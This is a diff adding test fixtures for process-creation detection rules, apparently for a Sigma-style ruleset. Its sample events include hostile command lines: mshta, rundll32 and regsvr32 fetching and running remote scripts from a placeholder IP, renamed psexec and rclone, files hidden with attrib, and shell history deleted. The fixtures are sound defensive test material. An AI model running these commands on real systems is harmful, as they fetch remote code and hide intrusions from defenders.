@@ -1,0 +1,83 @@
+win_proc_mshta_remote_or_inline_script:
+  match:
+    - Image: 'C:\Windows\System32\mshta.exe'
+      OriginalFileName: 'MSHTA.EXE'
+      CommandLine: 'mshta.exe http://203.0.113.10/update.hta'
+    - Image: 'C:\Windows\SysWOW64\mshta.exe'
+      OriginalFileName: 'MSHTA.EXE'
+      CommandLine: 'mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""powershell""")(window.close)'
+  no_match:
+    - Image: 'C:\Windows\System32\mshta.exe'
+      OriginalFileName: 'MSHTA.EXE'
+      CommandLine: 'mshta.exe "C:\Program Files\Vendor\setup.hta"'
+
+win_proc_rundll32_suspicious_execution:
+  match:
+    - Image: 'C:\Windows\System32\rundll32.exe'
+      OriginalFileName: 'RUNDLL32.EXE'
+      CommandLine: 'rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:http://203.0.113.10/a.sct")'
+    - Image: 'C:\Windows\System32\rundll32.exe'
+      OriginalFileName: 'RUNDLL32.EXE'
+      CommandLine: 'C:\Windows\System32\rundll32.exe'
+  no_match:
+    - Image: 'C:\Windows\System32\rundll32.exe'
+      OriginalFileName: 'RUNDLL32.EXE'
+      CommandLine: 'rundll32.exe shell32.dll,Control_RunDLL desk.cpl'
+
+win_proc_regsvr32_remote_scriptlet:
+  match:
+    - Image: 'C:\Windows\System32\regsvr32.exe'
+      OriginalFileName: 'REGSVR32.EXE'
+      CommandLine: 'regsvr32 /s /n /u /i:http://203.0.113.10/file.sct scrobj.dll'
+    - Image: 'C:\Users\Public\r.exe'
+      OriginalFileName: 'REGSVR32.EXE'
+      CommandLine: 'r.exe -s -i:https://203.0.113.10/x.sct'
+  no_match:
+    - Image: 'C:\Windows\System32\regsvr32.exe'
+      OriginalFileName: 'REGSVR32.EXE'
+      CommandLine: 'regsvr32 /s "C:\Program Files\Vendor\plugin.dll"'
+
+win_proc_renamed_dual_use_tool:
+  match:
+    - Image: 'C:\Windows\Temp\svchelper.exe'
+      OriginalFileName: 'psexec.c'
+    - Image: 'C:\ProgramData\winupd.exe'
+      OriginalFileName: 'rclone.exe'
+  no_match:
+    - Image: 'C:\Tools\Sysinternals\PsExec64.exe'
+      OriginalFileName: 'psexec.c'
+    - Image: 'C:\Windows\System32\notepad.exe'
+      OriginalFileName: 'NOTEPAD.EXE'
+
+win_proc_system_binary_unexpected_location:
+  match:
+    - Image: 'C:\Users\anna\AppData\Roaming\svchost.exe'
+    - Image: 'C:\Windows\Temp\lsass.exe'
+  no_match:
+    - Image: 'C:\Windows\System32\svchost.exe'
+    - Image: '\SystemRoot\System32\smss.exe'
+
+win_proc_attrib_hide_files:
+  match:
+    - Image: 'C:\Windows\System32\attrib.exe'
+      OriginalFileName: 'ATTRIB.EXE'
+      CommandLine: 'attrib +h +s C:\ProgramData\cache\loader.exe'
+  no_match:
+    - Image: 'C:\Windows\System32\attrib.exe'
+      OriginalFileName: 'ATTRIB.EXE'
+      CommandLine: 'attrib +h +s "C:\Users\anna\Music\desktop.ini"'
+    - Image: 'C:\Windows\System32\attrib.exe'
+      OriginalFileName: 'ATTRIB.EXE'
+      CommandLine: 'attrib -r C:\Temp\report.docx'
+
+lnx_proc_shell_history_tampering:
+  match:
+    - Image: '/usr/bin/rm'
+      CommandLine: 'rm -f /root/.bash_history'
+    - Image: '/usr/bin/bash'
+      CommandLine: 'bash -c unset HISTFILE; ./x'
+  no_match:
+    - Image: '/usr/bin/cat'
+      CommandLine: 'cat /home/dev/.bash_history'
+    - Image: '/usr/bin/rm'
+      CommandLine: 'rm -rf /tmp/build'
